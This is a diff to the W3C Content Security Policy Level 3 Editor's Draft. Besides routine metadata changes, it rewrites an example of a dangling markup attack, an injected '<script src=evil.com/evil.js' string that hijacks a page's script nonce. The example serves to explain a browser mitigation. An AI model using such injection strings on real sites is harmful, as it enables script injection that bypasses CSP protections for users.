@@ -7,7 +7,7 @@
   <link href="https://www.w3.org/StyleSheets/TR/2021/W3C-ED" rel="stylesheet">
   <meta content="Bikeshed version e0b165ae4, updated Mon Nov 2 15:16:49 2026 -0800" name="generator">
   <link href="https://www.w3.org/TR/CSP3/" rel="canonical">
-  <meta content="e3461f7cc5296346e2fbbcfb24bbd05eb54a3fb5" name="revision">
+  <meta content="a204fd8e7dbc8455d5efa43bbffde063aff04e4a" name="revision">
   <meta content="dark light" name="color-scheme">
   <link href="https://www.w3.org/StyleSheets/TR/2021/dark.css" media="(prefers-color-scheme: dark)" rel="stylesheet" type="text/css">
 <style>
@@ -813,7 +813,7 @@ var[data-var-color="6"] { --var-vg: #FFBCF2; }
 </p>
    <h1>Content Security Policy Level 3</h1>
    <p id="w3c-state"><a href="https://www.w3.org/standards/types/#ED">Editor’s Draft</a>,
-    <time class="dt-updated" datetime="2026-11-11">11 November 2026</time></p>
+    <time class="dt-updated" datetime="2026-12-08">8 December 2026</time></p>
    <details open>
     <summary>More details about this document</summary>
     <div data-fill-with="spec-metadata">
@@ -5832,18 +5832,20 @@ http://example.com 'strict-dynamic' 'unsafe-inline'
     <p>Dangling markup attacks such as those discussed in <a data-link-type="biblio" href="#biblio-filedescriptor-2015" title="CSP 2015">[FILEDESCRIPTOR-2015]</a>
   can be used to repurpose a page’s legitimate nonces for injections. For
   example, given an injection point before a <code><a data-link-type="element" href="https://html.spec.whatwg.org/multipage/scripting.html#script" id="ref-for-script①⓪">script</a></code> element:</p>
-<pre class="highlight"><c- p>&lt;</c-><c- f>p</c-><c- p>></c->Hello, [INJECTION POINT]<c- p>&lt;/</c-><c- f>p</c-><c- p>></c->
-<c- p>&lt;</c-><c- f>script</c-> <c- e>nonce</c-><c- o>=</c-><c- s>abc</c-> <c- e>src</c-><c- o>=</c-><c- s>/good.js</c-><c- p>>&lt;/</c-><c- f>script</c-><c- p>></c->
+<pre class="highlight"><c- p>&lt;</c-><c- f>p</c-><c- p>></c->Hello, [INJECTION POINT]
+  <c- p>&lt;</c-><c- f>script</c-> <c- e>nonce</c-><c- o>=</c-><c- s>abc</c-> <c- e>src</c-><c- o>=</c-><c- s>/good.js</c-><c- p>>&lt;/</c-><c- f>script</c-><c- p>></c->
+<c- p>&lt;/</c-><c- f>p</c-><c- p>></c->
 </pre>
-    <p>If an attacker injects the string "<code>&lt;script src='https://evil.com/evil.js' </code>",
+    <p>If an attacker injects the string "<code>&lt;script src='https://evil.com/evil.js'</code>",
   then the browser will receive the following:</p>
-<pre class="highlight"><c- p>&lt;</c-><c- f>p</c-><c- p>></c->Hello, <c- p>&lt;</c-><c- f>script</c-> <c- e>src</c-><c- o>=</c-><c- s>'https://evil.com/evil.js'</c-> &lt;/<c- e>p</c-><c- p>></c->
-<c- o>&lt;</c->script nonce<c- o>=</c->abc src<c- o>=</c->/good.js><c- p>&lt;/</c-><c- f>script</c-><c- p>></c->
+<pre class="highlight"><c- p>&lt;</c-><c- f>p</c-><c- p>></c->Hello, <c- p>&lt;</c-><c- f>script</c-> <c- e>src</c-><c- o>=</c-><c- s>'https://evil.com/evil.js'</c->
+  &lt;<c- e>script</c-> <c- e>nonce</c-><c- o>=</c-><c- s>abc</c-> <c- e>src</c-><c- o>=</c-><c- s>/good.js</c-><c- p>>&lt;/</c-><c- f>script</c-><c- p>></c->
+<c- p>&lt;/</c-><c- f>p</c-><c- p>></c->
 </pre>
-    <p>It will then parse that code, ending up with a <code><a data-link-type="element" href="https://html.spec.whatwg.org/multipage/scripting.html#script" id="ref-for-script①①">script</a></code> element with a
-  <code>src</code> attribute pointing to a malicious payload, an attribute named <code>&lt;/p></code>,
-  an attribute named "<code>&lt;script</code>", a <code>nonce</code> attribute, and a
-  second <code>src</code> attribute which is helpfully discarded as duplicate by the parser.</p>
+    <p>It will then parse that code, ending up with a <code><a data-link-type="element" href="https://html.spec.whatwg.org/multipage/scripting.html#script" id="ref-for-script①①">script</a></code> element with a <code>src</code>
+  attribute pointing to a malicious payload, an attribute named
+  "<code>&lt;script</code>", and a <code>nonce</code> attribute (while the second <code>src</code>
+  attribute is helpfully discarded as duplicate by the parser).</p>
     <p>The <a href="#is-element-nonceable">§ 6.7.3.1 Is element nonceable?</a> algorithm attempts to mitigate this specific
   attack by walking through <code><a data-link-type="element" href="https://html.spec.whatwg.org/multipage/scripting.html#script" id="ref-for-script①②">script</a></code> or <code><a data-link-type="element" href="https://html.spec.whatwg.org/multipage/semantics.html#the-style-element" id="ref-for-the-style-element③">style</a></code> element attributes, looking for the
   string "<code>&lt;script</code>" or "<code>&lt;style</code>" in their names or values.</p>
